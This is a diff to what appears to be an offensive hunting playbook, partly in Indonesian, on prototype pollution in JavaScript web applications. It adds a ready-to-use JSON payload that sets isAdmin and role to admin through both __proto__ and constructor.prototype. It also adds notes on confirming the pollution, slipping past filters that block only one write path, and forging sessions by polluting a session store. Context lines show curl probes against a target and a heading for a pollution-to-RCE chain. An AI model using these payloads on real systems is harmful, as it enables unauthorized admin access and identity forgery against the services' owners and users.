@@ -73,6 +73,25 @@ curl -s "https://$TARGET/api/data?constructor[prototype][admin]=1"
 curl -s "https://$TARGET/api/me" | grep -i "polluted\|isAdmin\|admin"
 ```
 
+### Polyglot one-shot (2026, @BRuteLogic)
+
+```json
+{"__proto__":{"path":"/brutepp","brutepp":"brutepp","isAdmin":true,"role":"admin"},"constructor":{"prototype":{"path":"/brutepp","brutepp":"brutepp","isAdmin":true,"role":"admin"}}}
+```
+
+- `path` → mem-pollute cookie `Path`; response `Set-Cookie: ...; Path=/brutepp`
+  = bukti kuat tanpa false positive.
+- `brutepp` → junk key; muncul di response/`for..in`/render = pollution
+  confirmed.
+- `__proto__` + `constructor.prototype` = dua jalur tulis; filter biasanya
+  hanya memblokir salah satu.
+- `isAdmin`/`role` → endpoint gated yang mengecek plain object flip ke admin.
+- **Session forgery:** jika token tak dikenal dibaca dari plain-object store
+  (`sessions[token]`), prototype lookup melewati key asli; pollute key itu
+  dengan object session untuk memalsukan identitas.
+- Root: `merge(config, req.body)` deep-merge; CVE-2019-7609 (Kibana, CVSS 10).
+- Chain lengkap: `hunt-parser-bypass` §5.
+
 ---
 
 ## Phase 3 — Prototype Pollution → RCE Chain
